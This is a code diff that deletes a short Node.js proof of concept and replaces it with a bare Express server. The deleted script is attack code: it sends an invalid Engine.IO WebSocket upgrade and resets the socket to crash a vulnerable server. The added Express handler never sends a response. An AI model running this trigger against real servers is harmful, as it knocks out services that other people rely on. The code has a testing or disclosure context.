@@ -1,24 +1,15 @@
-const net = require("node:net");
-const http = require("node:http");
-const { Server } = require("engine.io");
+const express = require('express')
+const app = express()
+const port = process.env.PORT || 5000
+const cors = require('cors');
 
-// Start a vulnerable Engine.IO server
-const engine = new Server();
-const server = http.createServer();
-engine.attach(server);
+// !important! 
+// you need to install the following libraries |express|[dotenv > if required]
+// or run this command >> npm i express dotenv 
 
-server.listen(3000, () => {
-  console.log("Vulnerable server listening on port 3000");
+app.use(cors(), (req , res)=>{
 
-  // Attacker: Send an invalid upgrade request and disconnect abruptly
-  const socket = net.connect(3000, () => {
-    socket.write(
-      "GET / HTTP/1.1\r\n" +
-      "Connection: Upgrade\r\n" +
-      "Upgrade: websocket\r\n" +
-      "\r\n"
-    );
-    // Disconnect before the 1000ms timeout
-    setTimeout(() => socket.resetAndDestroy(), 10);
-  });
-});
+})
+
+
+app.listen(port , ()=> console.log('> Server is up and running on port : ' + port))
